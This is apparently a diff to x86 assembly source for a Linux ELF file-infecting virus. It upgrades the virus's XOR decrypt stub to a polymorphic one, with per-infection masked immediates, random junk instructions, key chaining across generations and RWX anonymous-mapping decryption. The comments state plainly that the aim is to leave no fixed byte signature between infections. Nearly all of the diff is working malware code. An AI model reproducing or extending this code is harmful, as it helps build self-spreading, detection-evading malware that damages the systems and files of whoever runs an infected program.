@@ -16,25 +16,32 @@
 #
 # At infection time (the appender):
 #   1. scans its own plaintext body for the exit patch point -> exitoff
-#   2. generates a key: low byte of time() ^ host mmap address
-#   3. copies the stub verbatim into the padding
-#   4. writes the key into the stub's key slot
-#   5. copies the body byte-wise, XOR'd, substituting the seven exit-patch
-#      bytes (bd <host entry> ff e5) while encrypting, so the decrypted
-#      body already contains the jump back to the host
+#   2. keys: K1 = the carrier's stub key (the byte before the body; 0 for
+#      the appender itself), K2 = fresh random (time() ^ mmap addr),
+#      M = K1 ^ K2
+#   3. copies the stub into the padding and re-encodes its six register
+#      immediates with M (the stub is polymorphic: no fixed strings)
+#   4. writes K2 into the stub's key slot
+#   5. copies the body byte-wise, XOR'd with K2, substituting the seven
+#      exit-patch bytes (bd <host entry> ff e5) while encrypting, so the
+#      decrypted body already contains the jump back to the host
 #   6. points e_entry at the stub
 #
 # At run time (the host):
 #   the kernel jumps to the stub, which
-#   1. mmap2's an anonymous RWX buffer and fills it with a plaintext copy
-#      of the stub followed by the copy-decrypted body. Copy-decrypting to
-#      a fresh buffer (instead of in place) is required twice over: the
+#   1. reads K from its key slot, replicates it into K4 (imul trick) and
+#      rides K4 in %ebp as mmap2's fd argument - MAP_ANONYMOUS ignores
+#      fd, so K4 survives the syscall for free
+#   2. mmap2's an anonymous RWX buffer and fills it with the stub (rep
+#      movsb, immediates still encrypted - they were decoded in registers)
+#      followed by the copy-decrypted body (dword-wise XOR with K4).
+#      Copy-decrypting to a fresh buffer is required twice over: the
 #      padding lives in the host's read-only text segment, and the mapping
 #      is file-backed - dirty pages would be written back and the file
 #      would silently decrypt itself on disk. An anonymous mapping never
-#      does. The stub copy matters too: a heap-resident virus needs the
-#      stub bytes in memory to plant them into further victims.
-#   2. jumps to body+5 ('main'), the same entry the plain appender uses
+#      does. The stub copy matters too: a heap-resident copy of the virus
+#      needs the stub bytes in memory to plant them into further victims.
+#   3. jumps to body+5 ('main'), the same entry the plain appender uses
 #      (entry = buffer + stub len + 5 skips the leading 'call vstart_addr')
 #
 # The stub deliberately sits before _vstart so the jmp trick's length
@@ -44,74 +51,102 @@
 .section .text
 
 # ----------------------------------------------------------------------------
-# the decrypt stub - the only plaintext bytes left in an infected host
+# the decrypt stub - the only plaintext left in an infected host, and it is
+# polymorphic: every 4-byte register immediate is stored XOR-encrypted with
+# the per-infection mask M (= K1 ^ K2, see the appender's infect) and
+# decoded at run time by XOR'ing it with K4 = K replicated across all four
+# bytes, where K is the key byte in the stub's key slot. no fixed byte
+# sequence survives between infections - the longest fixed run left is the
+# decrypt loop itself.
+#
+# K4 rides in %ebp, which doubles as mmap2's fd argument: MAP_ANONYMOUS
+# makes the kernel ignore fd, so K4 survives the syscall for free.
 # ----------------------------------------------------------------------------
 _stub:
     call stub_addr            # push the address of stub_addr (next insn)
 
 stub_addr:
     pop  %ebp                 # ebp = stub_addr = _stub + 5 (position indep)
-    push %ebp                 # save it across mmap2 (ebp is the fd argument)
+    push %ebp                 # save it (popped back into ecx after mmap2)
 
-    # mmap2(NULL, STUB_LEN + VLEN + 5, RWX, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0)
+    # junk placeholder: 8 bytes the appender overwrites with random
+    # push/pop pairs when it plants the stub. keeping the junk in the
+    # source means every carrier (the appender's own .text, a file,
+    # the heap) has the same stub length and the same self-relative
+    # offsets, so a heap-resident copy can plant the stub verbatim
+    .byte 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90
+
+    # read the key byte from the slot and replicate it across all four
+    # bytes: K4 = K | K<<8 | K<<16 | K<<24 (the imul trick). the disp8
+    # is a placeholder - the appender rewrites it when it plants the
+    # stub (the slot sits 8 bytes of junk further down)
+    movzbl 93(%ebp), %ebx          # ebx = K
+    imul $0x01010101, %ebx, %ebx    # ebx = K4
+    mov  %ebx, %ebp                 # ebp = K4 (doubles as mmap2's fd arg)
+
+    # mmap2(NULL, LEN, RWX, MAP_PRIVATE|MAP_ANONYMOUS, K4, 0)
     # i386 mmap2 args: ebx=addr ecx=len edx=prot esi=flags ebp=fd edi=off
-    # the buffer holds BOTH a plaintext copy of the stub and the decrypted
-    # body: a heap-resident copy of the virus needs the stub bytes in
-    # memory so it can plant them into further victims (it would otherwise
-    # read the stub at vstart - STUB_LEN, which is before the buffer).
-    # note the +5: the jmp trick measures vend as the return address of
-    # 'call vend_addr', so the body is [_vstart, _vend+5) and the trailing
-    # call instruction itself is part of the encrypted payload
+    # every immediate is stored encrypted: mov $enc,%reg; xor %ebp,%reg.
+    # each IA_ label sits on the 1-byte opcode so the appender knows where
+    # the immediate bytes are. the +5 on the length: the jmp trick measures
+    # vend as the return address of 'call vend_addr', so the body is
+    # [_vstart, _vend+5) and the trailing call is part of the payload
+    IA_MMAP:
     mov  $192, %eax           # mmap2
+    xor  %ebp, %eax
     xor  %ebx, %ebx           # addr = NULL, let the kernel pick
+    IA_LEN:
     mov  $(stub_end - _stub + _vend + 5 - _vstart), %ecx   # len = stub + body
+    xor  %ebp, %ecx
+    IA_PROT:
     mov  $7, %edx             # prot = RWX
+    xor  %ebp, %edx
+    IA_FLAGS:
     mov  $34, %esi            # flags = MAP_PRIVATE|MAP_ANONYMOUS
-    mov  $-1, %ebp            # fd = -1 (ignored for anonymous mappings)
-    xor  %edi, %edi           # offset = 0
+    xor  %ebp, %esi
+    xor  %edi, %edi           # offset = 0 (fd = ebp = K4, ignored)
     int  $0x80
     # on failure eax < 0 and we would copy into garbage; an anonymous
     # mapping of ~1.5k never fails in practice
     mov  %eax, %edi           # edi = dest
 
-    # copy the whole stub [_stub, stub_end) verbatim to dest
+    # copy the whole stub [_stub, stub_end) to dest with rep movsb. the
+    # copy keeps the stub's immediates encrypted (they were decoded in
+    # registers, the bytes never change) - a heap-resident copy needs the
+    # stub bytes in memory to plant them into further victims.
     pop  %ecx                 # ecx = stub_addr
     sub  $5, %ecx             # ecx = _stub (include the leading call)
-    mov  $(stub_end - _stub), %ebx
-copy_stub_heap:
-    movb (%ecx), %al
-    movb %al, (%edi)
-    inc  %ecx
-    inc  %edi
-    dec  %ebx
-    jnz  copy_stub_heap
-    # after the copy: ecx = stub_end == start of the file ciphertext,
-    #               edi = dest + STUB_LEN == start of the body buffer
+    mov  %ecx, %esi           # esi = src
+    IA_CLEN:
+    mov  $(stub_end - _stub), %ecx   # count = STUB_LEN
+    xor  %ebp, %ecx
+    rep  movsb                # dest[0..STUB_LEN) = stub
+    # after the copy: esi = stub_end == start of the file ciphertext,
+    #                 edi = dest + STUB_LEN == start of the body buffer
 
-    # key slot is the last byte of the stub
-    movzbl -1(%ecx), %edx     # edx = key byte
+    # jump target: body+5 is 'main', the same entry the plain appender
+    # uses (the leading 'call vstart_addr' is skipped)
+    lea  5(%edi), %edx        # edx = dest + STUB_LEN + 5
 
-    # copy-decrypt the body: ciphertext in the file mapping -> heap.
-    # in-place decryption is impossible: the padding lives in the host's
-    # read-only text segment, and the mapping is file-backed, so dirty
-    # pages would be written back and the file would silently decrypt
-    # itself on disk. an anonymous buffer never does.
-    mov  $(_vend + 5 - _vstart), %ebx   # counter = body length (incl. the call)
+    # copy-decrypt the body four bytes at a time: ciphertext in the file
+    # mapping -> heap. in-place decryption is impossible: the padding lives
+    # in the host's read-only text segment, and the mapping is file-backed,
+    # so dirty pages would be written back and the file would silently
+    # decrypt itself on disk. an anonymous buffer never does. the rounded
+    # dword count over-copies at most 3 bytes into the page's zero tail
+    IA_VLEN:
+    mov  $((_vend + 5 - _vstart + 3) / 4), %ebx   # count in dwords
+    xor  %ebp, %ebx
 decrypt:
-    movb (%ecx), %al          # ciphertext byte
-    xorb %dl, %al             # XOR with the key
-    movb %al, (%edi)          # store plaintext byte at dest
-    inc  %ecx
-    inc  %edi
+    movl (%esi), %eax         # ciphertext dword
+    xorl %ebp, %eax           # XOR with K4
+    movl %eax, (%edi)         # store plaintext dword at dest
+    add  $4, %esi
+    add  $4, %edi
     dec  %ebx
     jnz  decrypt
 
-    # jump into the decrypted body: edi holds dest+STUB_LEN+VLEN+5, so step
-    # back to dest and add STUB_LEN+5 - body+5 is 'main', the same entry
-    # the unencrypted appender uses (the 'call vstart_addr' is skipped)
-    sub  $(stub_end - _stub + _vend + 5 - _vstart), %edi
-    add  $(stub_end - _stub + 5), %edi
-    jmp  *%edi
+    jmp  *%edx                # into the decrypted body
 
 # key slot: the appender overwrites this byte when it plants the stub
 KEY:
@@ -518,6 +553,28 @@ find_ep_next:
     mov $-1, %ebx
     ret
 
+enc_imm:
+    # arguments
+    #  edi: address of the 4-byte immediate to encode
+    #  dl:  the mask (M)
+    # XORs the four bytes at (%edi) with %dl, in place
+    movb (%edi), %al
+    xorb %dl, %al
+    movb %al, (%edi)
+    inc  %edi
+    movb (%edi), %al
+    xorb %dl, %al
+    movb %al, (%edi)
+    inc  %edi
+    movb (%edi), %al
+    xorb %dl, %al
+    movb %al, (%edi)
+    inc  %edi
+    movb (%edi), %al
+    xorb %dl, %al
+    movb %al, (%edi)
+    ret
+
 infect:
     # arguments: 
     #  eax contains ptr to mmap memory host
@@ -554,22 +611,37 @@ infect:
     call find_exitoff
     mov %ebx, 24(%esp)
 
-    # --- 2. generate the key: low byte of time() ^ host mmap addr ---
-    # the clock differs between runs, the mmap address differs per
-    # mapping (and with ASLR per process), so every infection gets a
-    # different key and therefore different ciphertext
+    # --- 2. keys ---
+    # K1: the carrier's stub key - the byte right before the body, i.e.
+    #     the key slot of the stub this copy was planted with. for the
+    #     appender itself that slot is still .byte 0; a heap-resident
+    #     copy carries the key it was planted with.
+    # K2: fresh random key for this victim: low byte of time() ^ mmap addr
+    # M  = K1 ^ K2: the mask the stub's immediates get re-encoded with -
+    #     the appender's plaintext immediates (K1 = 0) become orig^K2 and
+    #     a heap copy's K1-encoded immediates become orig^K2 too, so the
+    #     victim's stub always decodes with K2 from its own slot
     mov $13, %eax            # time
     xor %ebx, %ebx           # tloc = NULL
     int $0x80
     xor 12(%esp), %eax
-    movb %al, 28(%esp)       # stash the key byte
+    movb %al, 28(%esp)       # K2
+    mov 4(%esp), %ecx        # vstart
+    movzbl -1(%ecx), %edx    # K1 = the byte before the body
+    xorb 28(%esp), %dl       # M = K1 ^ K2
+    movb %dl, 30(%esp)       # stash M
 
-    # --- 3. copy the stub verbatim (plaintext) into the padding ---
+    # --- 3. copy the stub into the padding, encoding its immediates ---
+    # the stub is copied in three pieces: the head [0,7) (call/pop/push),
+    # 8 bytes of junk (four push/pop pairs picked from K2's bits - they
+    # are harmless and they break up the stub's fixed prefix so no long
+    # fixed string survives between infections), then the tail
+    # [7, STUB_LEN). every stub offset past the junk shifts by 8.
     # src = vstart + (_stub - _vstart)  (the stub sits before the body)
     mov 4(%esp), %ecx
     add $(_stub - _vstart), %ecx
     mov 16(%esp), %esi
-    mov $(stub_end - _stub), %ebx
+    mov $7, %ebx
 copy_stub:
     movb (%ecx), %al
     movb %al, (%esi)
@@ -578,7 +650,80 @@ copy_stub:
     dec %ebx
     jnz copy_stub
 
-    # --- 4. write the key into the stub's key slot ---
+
+    # junk: four 2-byte push/pop pairs from the pool, picked two bits
+    # at a time from K2. ecx (the stub source pointer) is saved across
+    # the loop - the pool-entry lea clobbers it
+    movzbl 28(%esp), %ebx        # K2
+    push %ecx
+    lea junk_pool, %edi
+    mov $4, %edx
+junk_loop:
+    movzbl %bl, %eax           # zero-extend: lea below uses the full eax
+    and $3, %al
+    lea (%edi,%eax,2), %ecx      # pool entry
+    movb (%ecx), %al
+    movb %al, (%esi)
+    movb 1(%ecx), %al
+    movb %al, 1(%esi)
+    add $2, %esi
+    shr $2, %bl
+    dec %edx
+    jnz junk_loop
+    pop %ecx
+
+
+    # stub tail [15, STUB_LEN): skip the junk placeholder in the source
+    add $8, %ecx
+    mov $(stub_end - _stub - 15), %ebx
+copy_stub_tail:
+    movb (%ecx), %al
+    movb %al, (%esi)
+    inc %ecx
+    inc %esi
+    dec %ebx
+    jnz copy_stub_tail
+
+
+    # --- 3b. fix up the stub's junk-adjusted bytes ---
+    # the slot disp8: the movzbl sits right after the junk (stub offset
+    # 15) and the disp8 is its fourth byte; the value is the slot offset
+    # from stub_addr, shifted by the junk
+    mov 16(%esp), %esi
+    add $18, %esi
+    movb $(KEY - stub_addr), (%esi)
+
+
+    # the six mov-immediates inside the stub were copied as-is; XOR
+    # each 4-byte immediate with M so no fixed bytes survive between
+    # infections (each IA_ label sits on the 1-byte opcode, the
+    # immediate follows it)
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_MMAP - _stub + 1), %edi
+    call enc_imm
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_LEN - _stub + 1), %edi
+    call enc_imm
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_PROT - _stub + 1), %edi
+    call enc_imm
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_FLAGS - _stub + 1), %edi
+    call enc_imm
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_CLEN - _stub + 1), %edi
+    call enc_imm
+    mov 16(%esp), %edi
+    movzbl 30(%esp), %edx
+    add $(IA_VLEN - _stub + 1), %edi
+    call enc_imm
+
+    # --- 4. write K2 into the stub's key slot (junk-shifted) ---
     mov 16(%esp), %esi
     add $(KEY - _stub), %esi
     movzbl 28(%esp), %eax
@@ -691,3 +836,12 @@ end_infect:
 
 _vend:
     call vend_addr
+
+# push/pop pairs used as junk inside the planted stub - picked from K2's
+# bits by the appender when it copies the stub. lives after _vend so it
+# is outside the body: never copied into victims, never encrypted
+junk_pool:
+    .byte 0x50, 0x58     # push %eax; pop %eax
+    .byte 0x52, 0x5a     # push %edx; pop %edx
+    .byte 0x51, 0x59     # push %ecx; pop %ecx
+    .byte 0x53, 0x5b     # push %ebx; pop %ebx
